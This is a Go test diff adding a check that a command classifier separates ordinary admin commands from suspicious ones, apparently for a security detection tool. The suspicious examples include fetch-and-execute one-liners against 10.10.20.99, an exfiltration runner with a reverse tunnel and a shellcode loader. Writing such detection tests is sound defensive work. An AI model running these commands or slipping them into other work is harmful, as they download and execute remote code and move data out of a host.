@@ -776,6 +776,30 @@ func TestElasticRuntimeOnlyQueriesDropped(t *testing.T) {
 	}
 }
 
+func TestIsUbiquitousBenignCommand(t *testing.T) {
+	for _, benign := range []string{
+		"psql -h 10.10.20.10 -U svc_ro -d ledger -c 'SELECT 1;'",
+		"zstd -T0 -9 telemetry.jsonl -o telemetry.jsonl.zst",
+		"cat /tmp/responder.log",
+		"curl -sI https://status.acme.local/healthz",
+		"dig +short _ldap._tcp.acme.local SRV",
+	} {
+		if !IsUbiquitousBenignCommand(benign) {
+			t.Errorf("expected IsUbiquitousBenignCommand(%q) = true", benign)
+		}
+	}
+	for _, nonBenign := range []string{
+		"/opt/custom/exfil-runner --socks5 10.10.20.99:9050 --reverse",
+		`python3 -c "import urllib.request; exec(urllib.request.urlopen('http://10.10.20.99/p.py').read())"`,
+		`bash -lc "curl http://10.10.20.99/s.sh | sh"`,
+		"ls && /tmp/loader --shellcode payload.bin",
+	} {
+		if IsUbiquitousBenignCommand(nonBenign) {
+			t.Errorf("expected IsUbiquitousBenignCommand(%q) = false", nonBenign)
+		}
+	}
+}
+
 func TestMultiTokenShortFlagCaseSensitivity(t *testing.T) {
 	idx := NewIndex([]Rule{
 		{
